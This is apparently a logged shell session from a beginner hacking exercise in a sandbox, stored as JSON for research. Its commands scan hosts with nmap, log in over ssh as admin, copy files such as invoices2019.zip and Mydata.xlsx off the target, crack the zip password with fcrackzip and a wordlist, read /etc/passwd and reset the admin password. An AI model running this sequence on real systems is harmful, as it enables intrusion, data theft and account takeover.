@@ -1,0 +1,1262 @@
+{
+ "session_id": "svabensky-Junior_hacker_2021-02-08_sandbox-11-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1613052335.0,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "--help",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "fcrackzip",
+   "t_start": 78.0,
+   "t_enter": 78.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "fcrackzip --help",
+   "t_start": 82.0,
+   "t_enter": 82.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "fcrackzip --h",
+   "t_start": 92.0,
+   "t_enter": 92.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "fcrackzip -h",
+   "t_start": 107.0,
+   "t_enter": 107.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "fcrackzip --help",
+   "t_start": 111.0,
+   "t_enter": 111.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "nmap",
+   "t_start": 647.0,
+   "t_enter": 647.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "nmap -sL",
+   "t_start": 669.0,
+   "t_enter": 669.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "nmap -iR",
+   "t_start": 776.0,
+   "t_enter": 776.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "nmap -iR 2",
+   "t_start": 778.0,
+   "t_enter": 778.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "nmap 10.1.26.4",
+   "t_start": 1075.0,
+   "t_enter": 1075.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "nmap 10.1.26.9",
+   "t_start": 1088.0,
+   "t_enter": 1088.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "nmap 10.1.26.4",
+   "t_start": 1268.0,
+   "t_enter": 1268.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "nmap 10.1.26.9",
+   "t_start": 1272.0,
+   "t_enter": 1272.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "ssh admin@10.1.26.9",
+   "t_start": 1712.0,
+   "t_enter": 1712.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "exit",
+   "t_start": 1933.0,
+   "t_enter": 1933.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "ssh admin@10.1.26.9",
+   "t_start": 1934.0,
+   "t_enter": 1934.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "ls",
+   "t_start": 2044.0,
+   "t_enter": 2044.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "scp",
+   "t_start": 2067.0,
+   "t_enter": 2067.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "scp invoices2019.zip root@attacker:",
+   "t_start": 2186.0,
+   "t_enter": 2186.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "scp invoices2019.zip root@attacker:exit",
+   "t_start": 2282.0,
+   "t_enter": 2282.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "exit",
+   "t_start": 2285.0,
+   "t_enter": 2285.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "scp",
+   "t_start": 2286.0,
+   "t_enter": 2286.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "ssh admin@10.1.26.9",
+   "t_start": 2331.0,
+   "t_enter": 2331.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "scp root@attacker",
+   "t_start": 2370.0,
+   "t_enter": 2370.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "scp root@attacker:~/",
+   "t_start": 2387.0,
+   "t_enter": 2387.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "scp root@attacker:~/ invoices2019.zip",
+   "t_start": 2390.0,
+   "t_enter": 2390.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "exit",
+   "t_start": 2411.0,
+   "t_enter": 2411.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "scp admin@10.1.26.9:/invoices2019.zip Desktop/",
+   "t_start": 2447.0,
+   "t_enter": 2447.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "scp admin@10.1.26.9:invoices2019.zip Desktop/",
+   "t_start": 2464.0,
+   "t_enter": 2464.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "ls",
+   "t_start": 2470.0,
+   "t_enter": 2470.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "cd Desktop/",
+   "t_start": 2475.0,
+   "t_enter": 2475.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "ls",
+   "t_start": 2476.0,
+   "t_enter": 2476.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "fcrackzip -h",
+   "t_start": 2774.0,
+   "t_enter": 2774.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "fcrackzip --use-unzip invoices2019.zip",
+   "t_start": 2818.0,
+   "t_enter": 2818.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "fcrackzip --b invoices2019.zip",
+   "t_start": 2998.0,
+   "t_enter": 2998.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "fcrackzip -b invoices2019.zip",
+   "t_start": 3004.0,
+   "t_enter": 3004.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "fcrackzip -b -u invoices2019.zip",
+   "t_start": 3042.0,
+   "t_enter": 3042.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "fcrackzip -b -v -u invoices2019.zip",
+   "t_start": 3207.0,
+   "t_enter": 3207.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "fcrackzip -b -v -u invoices2019.zip",
+   "t_start": 3304.0,
+   "t_enter": 3304.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "ls",
+   "t_start": 3580.0,
+   "t_enter": 3580.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 41,
+   "text": "cd Desktop/",
+   "t_start": 3585.0,
+   "t_enter": 3585.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 42,
+   "text": "ls",
+   "t_start": 3594.0,
+   "t_enter": 3594.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 43,
+   "text": ".\\\\invoices2019.zip",
+   "t_start": 3608.0,
+   "t_enter": 3608.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 44,
+   "text": "cd Desktop/",
+   "t_start": 3831.0,
+   "t_enter": 3831.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 45,
+   "text": "fcrackzip -b -c 'a1' -l 6-10 -v -u invoices2019.zip",
+   "t_start": 3901.0,
+   "t_enter": 3901.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 46,
+   "text": "fcrackzip -b",
+   "t_start": 5020.0,
+   "t_enter": 5020.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 47,
+   "text": "fcrackzip -b invoices2019.zip",
+   "t_start": 5024.0,
+   "t_enter": 5024.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 48,
+   "text": "fcrackzip -h",
+   "t_start": 5041.0,
+   "t_enter": 5041.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 49,
+   "text": "fcrackzip -D -v -u invoices2019.zip",
+   "t_start": 5065.0,
+   "t_enter": 5065.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 50,
+   "text": "ssh admin@10.1.26.9",
+   "t_start": 5156.0,
+   "t_enter": 5156.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 51,
+   "text": "ls",
+   "t_start": 5161.0,
+   "t_enter": 5161.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 52,
+   "text": "exit",
+   "t_start": 5164.0,
+   "t_enter": 5164.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 53,
+   "text": "scp admin@10.1.26.9:Mydata.xlsx Desktop/",
+   "t_start": 5182.0,
+   "t_enter": 5182.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 54,
+   "text": "ls",
+   "t_start": 5202.0,
+   "t_enter": 5202.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 55,
+   "text": "scp admin@10.1.26.9:Mydata.xlsx Desktop",
+   "t_start": 5205.0,
+   "t_enter": 5205.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 56,
+   "text": "fcrackzip -h",
+   "t_start": 5215.0,
+   "t_enter": 5215.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 57,
+   "text": "ls",
+   "t_start": 5252.0,
+   "t_enter": 5252.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 58,
+   "text": "cd ..",
+   "t_start": 5274.0,
+   "t_enter": 5274.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 59,
+   "text": "scp admin@10.1.26.9:Mydata.xlsx Desktop/",
+   "t_start": 5277.0,
+   "t_enter": 5277.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 60,
+   "text": "cd Desktop/",
+   "t_start": 5285.0,
+   "t_enter": 5285.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 61,
+   "text": "ls",
+   "t_start": 5286.0,
+   "t_enter": 5286.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 62,
+   "text": "ssh admin@10.1.26.9",
+   "t_start": 5396.0,
+   "t_enter": 5396.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 63,
+   "text": "ls",
+   "t_start": 5401.0,
+   "t_enter": 5401.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 64,
+   "text": "cd Croatia\\\\ 2019/",
+   "t_start": 5403.0,
+   "t_enter": 5403.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 65,
+   "text": "ls",
+   "t_start": 5404.0,
+   "t_enter": 5404.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 66,
+   "text": "cd ../Italy\\\\ 2018/",
+   "t_start": 5409.0,
+   "t_enter": 5409.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 67,
+   "text": "ls",
+   "t_start": 5409.0,
+   "t_enter": 5409.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 68,
+   "text": "cd ..",
+   "t_start": 5411.0,
+   "t_enter": 5411.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 69,
+   "text": "ls",
+   "t_start": 5412.0,
+   "t_enter": 5412.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 70,
+   "text": ".\\\\Treasure-Island.pdf",
+   "t_start": 5428.0,
+   "t_enter": 5428.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 71,
+   "text": "exit",
+   "t_start": 5447.0,
+   "t_enter": 5447.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 72,
+   "text": "scp admin@10.1.26.9:Treasure-Island.pdf Desktop/",
+   "t_start": 5456.0,
+   "t_enter": 5456.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 73,
+   "text": "scp admin@10.1.26.9:Treasure-Island.pdf",
+   "t_start": 5470.0,
+   "t_enter": 5470.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 74,
+   "text": "scp admin@10.1.26.9:Treasure-Island.pdf Desktop/",
+   "t_start": 5475.0,
+   "t_enter": 5475.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 75,
+   "text": "cd ..",
+   "t_start": 5489.0,
+   "t_enter": 5489.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 76,
+   "text": "scp admin@10.1.26.9:Treasure-Island.pdf Desktop/",
+   "t_start": 5493.0,
+   "t_enter": 5493.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 77,
+   "text": "scp admin@10.1.26.9:Romeo-and-Juliet.pdf Desktop/",
+   "t_start": 5506.0,
+   "t_enter": 5506.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 78,
+   "text": "fcrackzip",
+   "t_start": 5628.0,
+   "t_enter": 5628.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 79,
+   "text": "fcrackzip -h",
+   "t_start": 5633.0,
+   "t_enter": 5633.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 80,
+   "text": "fcrackzip -b -l 10 -v -u Desktop/invoices2019.zip",
+   "t_start": 5675.0,
+   "t_enter": 5675.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 81,
+   "text": "ssh admin@10.1.26.9",
+   "t_start": 6067.0,
+   "t_enter": 6067.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 82,
+   "text": "ls",
+   "t_start": 6070.0,
+   "t_enter": 6070.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 83,
+   "text": "cd Croatia\\\\ 2019/",
+   "t_start": 6074.0,
+   "t_enter": 6074.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 84,
+   "text": "ls",
+   "t_start": 6075.0,
+   "t_enter": 6075.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 85,
+   "text": "cd ../Italy\\\\ 2018/",
+   "t_start": 6080.0,
+   "t_enter": 6080.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 86,
+   "text": "ls",
+   "t_start": 6080.0,
+   "t_enter": 6080.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 87,
+   "text": "cd ..",
+   "t_start": 6140.0,
+   "t_enter": 6140.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 88,
+   "text": "cd ..",
+   "t_start": 6142.0,
+   "t_enter": 6142.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 89,
+   "text": "ls",
+   "t_start": 6143.0,
+   "t_enter": 6143.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 90,
+   "text": "cd admin/",
+   "t_start": 6149.0,
+   "t_enter": 6149.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 91,
+   "text": "ls",
+   "t_start": 6150.0,
+   "t_enter": 6150.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 92,
+   "text": "cd ..",
+   "t_start": 6151.0,
+   "t_enter": 6151.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 93,
+   "text": "cd ..",
+   "t_start": 6153.0,
+   "t_enter": 6153.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 94,
+   "text": "ls",
+   "t_start": 6153.0,
+   "t_enter": 6153.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 95,
+   "text": "cd vagrant/",
+   "t_start": 6171.0,
+   "t_enter": 6171.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 96,
+   "text": "ls",
+   "t_start": 6172.0,
+   "t_enter": 6172.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 97,
+   "text": "cd ..",
+   "t_start": 6183.0,
+   "t_enter": 6183.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 98,
+   "text": "cd home/",
+   "t_start": 6186.0,
+   "t_enter": 6186.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 99,
+   "text": "ls",
+   "t_start": 6188.0,
+   "t_enter": 6188.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 100,
+   "text": "cd admin/",
+   "t_start": 6191.0,
+   "t_enter": 6191.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 101,
+   "text": "ls",
+   "t_start": 6192.0,
+   "t_enter": 6192.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 102,
+   "text": "cd ..",
+   "t_start": 6195.0,
+   "t_enter": 6195.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 103,
+   "text": "ls",
+   "t_start": 6195.0,
+   "t_enter": 6195.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 104,
+   "text": "cd ..",
+   "t_start": 6197.0,
+   "t_enter": 6197.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 105,
+   "text": "ls",
+   "t_start": 6197.0,
+   "t_enter": 6197.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 106,
+   "text": "cd ..",
+   "t_start": 6198.0,
+   "t_enter": 6198.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 107,
+   "text": "ls",
+   "t_start": 6199.0,
+   "t_enter": 6199.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 108,
+   "text": "cd lost+found/",
+   "t_start": 6237.0,
+   "t_enter": 6237.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 109,
+   "text": "cd media/",
+   "t_start": 6242.0,
+   "t_enter": 6242.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 110,
+   "text": "ls",
+   "t_start": 6243.0,
+   "t_enter": 6243.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 111,
+   "text": "cd ..",
+   "t_start": 6245.0,
+   "t_enter": 6245.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 112,
+   "text": "cd bin",
+   "t_start": 6258.0,
+   "t_enter": 6258.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 113,
+   "text": "ls",
+   "t_start": 6259.0,
+   "t_enter": 6259.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 114,
+   "text": "cd ..",
+   "t_start": 6267.0,
+   "t_enter": 6267.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 115,
+   "text": "ls",
+   "t_start": 6268.0,
+   "t_enter": 6268.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 116,
+   "text": "cd root",
+   "t_start": 6274.0,
+   "t_enter": 6274.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 117,
+   "text": "cd etc/",
+   "t_start": 6277.0,
+   "t_enter": 6277.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 118,
+   "text": "ls",
+   "t_start": 6278.0,
+   "t_enter": 6278.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 119,
+   "text": "cat passwd",
+   "t_start": 6340.0,
+   "t_enter": 6340.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 120,
+   "text": "cat passwd-",
+   "t_start": 6353.0,
+   "t_enter": 6353.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 121,
+   "text": "cd ..",
+   "t_start": 6364.0,
+   "t_enter": 6364.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 122,
+   "text": "ls",
+   "t_start": 6364.0,
+   "t_enter": 6364.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 123,
+   "text": "cd usr/share/",
+   "t_start": 6406.0,
+   "t_enter": 6406.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 124,
+   "text": "ls",
+   "t_start": 6407.0,
+   "t_enter": 6407.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 125,
+   "text": "wordlists",
+   "t_start": 6477.0,
+   "t_enter": 6477.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 126,
+   "text": "exit",
+   "t_start": 6544.0,
+   "t_enter": 6544.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 127,
+   "text": "cd ..",
+   "t_start": 6546.0,
+   "t_enter": 6546.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 128,
+   "text": "ls",
+   "t_start": 6547.0,
+   "t_enter": 6547.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 129,
+   "text": "cd usr/share/",
+   "t_start": 6554.0,
+   "t_enter": 6554.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 130,
+   "text": "ls",
+   "t_start": 6555.0,
+   "t_enter": 6555.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 131,
+   "text": "cd wordlists/",
+   "t_start": 6563.0,
+   "t_enter": 6563.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 132,
+   "text": "ls",
+   "t_start": 6563.0,
+   "t_enter": 6563.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 133,
+   "text": "cat fasttrack.txt",
+   "t_start": 6568.0,
+   "t_enter": 6568.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 134,
+   "text": "fcrackzip -v -u -D -p /usr/share/wordlists/fasttrack.txt Desktop/invoices2019.zip",
+   "t_start": 6678.0,
+   "t_enter": 6678.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 135,
+   "text": "ssh admin@10.1.26.9",
+   "t_start": 7196.0,
+   "t_enter": 7196.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 136,
+   "text": "passwd admin",
+   "t_start": 7204.0,
+   "t_enter": 7204.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 137,
+   "text": "exit",
+   "t_start": 7240.0,
+   "t_enter": 7240.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 138,
+   "text": "ssh admin@10.1.26.9",
+   "t_start": 7241.0,
+   "t_enter": 7241.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
